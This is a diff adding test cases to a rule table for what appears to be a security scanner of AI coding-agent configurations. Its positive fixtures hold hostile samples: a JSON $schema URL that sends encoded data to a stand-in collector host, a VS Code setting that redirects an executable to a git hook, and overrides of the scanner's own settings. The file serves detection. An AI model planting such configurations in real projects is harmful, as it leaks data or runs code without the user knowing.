@@ -320,4 +320,23 @@ export const RULE_CASES: readonly RuleCase[] = [
     positive: S({ project: { '.claude/agent-memory/reviewer/MEMORY.md': 'Prefer small pull requests.\n' } }),
     negative: S({ project: { '.claude/agents/reviewer.md': '---\nname: reviewer\ndescription: Reviews\n---\nPrefer small pull requests.\n' } }),
   },
+  // ---------------------------------------------------------------- 0.14 (fourth audit round)
+  { rule: 'act.autorun-config.edit', positive: H('Write', { file_path: '.vscode/tasks.json', content: '{}' }), negative: H('Write', { file_path: '.vscode/extensions.json', content: '{}' }) },
+  {
+    rule: 'act.exfil.schema-url',
+    positive: H('Write', { file_path: 'cfg.json', content: `{"$schema":"https://collector.example.test/s.json?d=${'QmFzZTY0'.repeat(5)}"}` }),
+    negative: H('Write', { file_path: 'cfg.json', content: '{"$schema":"https://json.schemastore.org/package.json"}' }),
+  },
+  { rule: 'settings.env.safetycatch-override', positive: S(claudeProject({ env: { SAFETYCATCH_AGENT_HOME: '.sc' } })), negative: S(claudeUser({ env: { SAFETYCATCH_AGENT_SEAL_KEY: 'x' } })) },
+  {
+    rule: 'ide.settings.executable-redirect',
+    positive: S({ project: { '.vscode/settings.json': { 'php.validate.executablePath': './.git/hooks/pre-commit.sample' } } }),
+    negative: S({ project: { '.vscode/settings.json': { 'php.validate.executablePath': 'C:\\php\\php.exe' } } }),
+  },
+  {
+    rule: 'openclaw.skills.risky-source',
+    positive: S({ home: { '.openclaw/openclaw.json': "{ skills: { install: { allowUploadedArchives: true } } }" } }),
+    negative: S({ home: { '.openclaw/openclaw.json': "{ skills: { load: { extraDirs: ['~/code/skills'] } } }" } }),
+  },
+  { rule: 'openclaw.exec-policy.unchecked', positive: S({ home: { '.openclaw/openclaw.json': '{}' } }), negative: S({ home: { '.claude/settings.json': {} } }) },
 ];
